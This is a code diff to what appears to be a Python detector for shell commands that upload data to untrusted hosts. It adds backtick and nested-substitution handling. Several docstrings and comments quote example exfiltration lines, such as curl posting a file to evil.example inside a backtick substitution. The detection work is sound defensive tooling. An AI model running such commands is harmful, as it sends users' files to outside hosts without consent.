@@ -473,6 +473,17 @@ def _pipes_to_shell(text: str) -> list[tuple[int, int, str]]:
     return hits
 
 
+def _redirects(text: str, index: int) -> bool:
+    """Whether the ``<`` or ``>`` just before ``index`` is a real redirection, not escaped:
+    an odd run of backslashes before it (``\\>``) makes it a literal character."""
+    if text[index - 1 : index] not in ("<", ">"):
+        return False
+    slashes = 0
+    while index - 2 - slashes >= 0 and text[index - 2 - slashes] == "\\":
+        slashes += 1
+    return slashes % 2 == 0
+
+
 def _scan_shell(
     text: str,
     start: int,
@@ -481,16 +492,26 @@ def _scan_shell(
     stack: list[str],
     stop: int = -1,
     comments: list[int] | None = None,
+    backticks: bool = False,
+    breaks: bool = False,
 ) -> tuple[int, str]:
     """Walk ``text[start:end]`` as shell, tracking quotes and ``$(``/``<(`` nesting in
     ``stack`` (the quote each substitution interrupted). Returns the offset just past the
     ``)`` that brings the nesting down to ``stop`` (-1 when none does) and the quote state.
-    A ``)`` inside quotes or a comment does not close: ``$(printf ')'``. Each comment's
-    ``#`` goes in ``comments``."""
+    A ``)`` inside quotes, a comment or (with ``backticks``) a backtick pair does not close:
+    ``$(printf ')'``. With ``breaks``, a command break at depth ``stop + 1`` ends the walk too.
+    Each comment's ``#`` goes in ``comments``."""
     index = start
     while index < end:
         char = text[index]
-        if quote == "'":
+        if quote.endswith("`"):
+            if char == "\\":
+                index += 1
+            elif char == "`":
+                quote = quote[:-1]
+        elif char == "`" and backticks and quote in ("", '"'):
+            quote += "`"  # a substitution's quotes are its own: `` "`printf ")"`" ``
+        elif quote == "'":
             if char == "'":
                 quote = ""
         elif quote == "$'":
@@ -520,6 +541,15 @@ def _scan_shell(
                 quote = stack.pop()
                 if len(stack) == stop:
                     return index + 1, quote
+        elif (
+            breaks
+            and char in ";|&"
+            and not quote
+            and len(stack) == stop + 1
+            and not _redirects(text, index)  # `2>&1`, `<&3`, `>|f`, not an escaped `\>;`
+            and not (char == "&" and text.startswith(">", index + 1))  # `&>f`
+        ):
+            return index + 1, quote
         elif not quote and stack and _CASE_WORD.match(text, index) and (
             index == start or text[index - 1] in " \t\n;&|("
         ):
@@ -831,6 +861,46 @@ def _is_trusted_destination(argument: str, domains: tuple[str, ...]) -> bool:
         return False
 
 
+_SUBSTITUTION_OPEN = re.compile(r"`|[$<]\(")
+
+
+def _nests_send(arguments: str, code: bool) -> bool:
+    """Whether a downloader in a substitution among the arguments sends, wherever the outer one
+    goes: `` curl -H "`curl -d @f https://evil.example/`" http://localhost/ ``. Each body runs to
+    its real close (`` $(curl ')' -d @f b) ``), and drops quoting only when that reveals a name."""
+    position, walk = 0, _Context(arguments)
+    while opened := _SUBSTITUTION_OPEN.search(arguments, position):
+        if code and walk.at(opened.start())[1] == "'":
+            position = opened.end()  # literal text: `-d '{"x":"$(curl ...)"}'`
+            continue
+        end = len(arguments)
+        if opened.group() == "`":
+            close = _UNESCAPED_BACKTICK.match(arguments, opened.end())
+            if close:
+                end = close.end() - 1
+        else:
+            paren, _ = _scan_shell(arguments, opened.end(), end, "", [""], stop=0, backticks=True)
+            if paren >= 0:
+                end = paren - 1
+        body = arguments[opened.end() : end]
+        found = list(_TRANSFER.finditer(body))
+        probe = body.translate(_DROP_QUOTING)
+        revealed = list(_TRANSFER.finditer(probe))
+        if len(revealed) > len(found):
+            body, found = probe, revealed  # quoting kept `'$x'` literal; here it hid a name
+        for number, transfer in enumerate(found, 1):
+            own = body[transfer.end() : found[number].start() if number < len(found) else len(body)]
+            # Its own text ends at a break (`| jq --arg n "$N"`) or at the `)` of a substitution
+            # around it (`$(echo $(curl a) -d @f)`), but not inside a pair: `` `a; b` ``.
+            cut, _ = _scan_shell(own, 0, len(own), "", [""], stop=0, backticks=True, breaks=True)
+            own = own[: cut - 1] if cut > 0 else own
+            sends = _SENDS_DATA[transfer.group("tool").lower()]
+            if sends.search(own.translate(_DROP_QUOTING)) or _expands(own, code):
+                return True
+        position = end + 1
+    return False
+
+
 def _sends_only_to_trusted(arguments: str, tool: str, domains: tuple[str, ...]) -> bool:
     # Repeated short commands are parsed once; long ones are not kept in memory.
     if len(arguments) <= 1024:
@@ -1058,7 +1128,7 @@ def _own_arguments(
             stop = close.end() - 1
     if nested:
         # A `$(` or subshell around it ends them at its `)`: `` $(wget a) curl -d @f b ``.
-        paren, _ = _scan_shell(line, end, stop, quote, [""], stop=0)
+        paren, _ = _scan_shell(line, end, stop, quote, [""], stop=0, backticks=code)
         if paren >= 0:
             stop = min(stop, paren - 1)
     # Only once nothing ended them earlier, since a later downloader would be read past
@@ -1103,7 +1173,12 @@ def _outbound_uploads(text: str, domains: tuple[str, ...]) -> list[tuple[int, in
             for transfer, reach in _sends_in(sending, begin, end, code):
                 tool = transfer.group("tool").lower()
                 proxied = proxy_at < offset + transfer.start()
-                if proxied or not _sends_only_to_trusted(line[transfer.end() : reach], tool, domains):
+                arguments = line[transfer.end() : reach]
+                if (
+                    proxied
+                    or not _sends_only_to_trusted(arguments, tool, domains)
+                    or _nests_send(arguments, code)
+                ):
                     stop = max(stop, offset + reach)
                     hits.append((offset + transfer.start(), stop, line[transfer.start() : reach]))
                     reported = True
